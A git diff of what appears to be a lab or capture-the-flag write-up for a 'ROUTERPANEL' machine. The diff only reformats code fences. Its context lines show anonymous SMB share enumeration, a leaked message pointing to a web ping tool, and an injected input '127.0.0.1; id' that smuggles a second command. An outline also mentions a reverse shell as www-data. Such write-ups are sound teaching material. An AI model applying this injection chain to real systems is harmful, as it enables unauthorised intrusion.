@@ -34,7 +34,7 @@ The observations in this case inform a review of service and share exposure and 
 
 ## Attack Chain Overview
 
-```
+```text
 Samba public share → message reveals /myrouterpanel web path
    → Ping parameter → OS command injection
    → Reverse shell as www-data
@@ -95,7 +95,7 @@ nxc smb $TARGET -u '' -p '' --shares
 ```
 
 **Output:**
-```
+```text
 SMB  10.128.153.160  445  ROUTERPANEL  public  READ
 SMB  10.128.153.160  445  ROUTERPANEL  IPC$         IPC Service (Samba 4.15.13-Ubuntu)
 ```
@@ -109,7 +109,7 @@ cat msg_for_administrator.txt
 ```
 
 **Output:**
-```
+```text
 dear Administrator,
 I would like to inform you that a new Ping system is being developed and
 I left the corresponding application in a specific path, which can be accessed
@@ -131,7 +131,7 @@ Browsed to `http://$TARGET/myrouterpanel`. The page presented a ping utility tha
 
 Tested for OS command injection by appending a second command with `;`:
 
-```
+```text
 http://$TARGET/myrouterpanel → input: 127.0.0.1; id
 ```
 
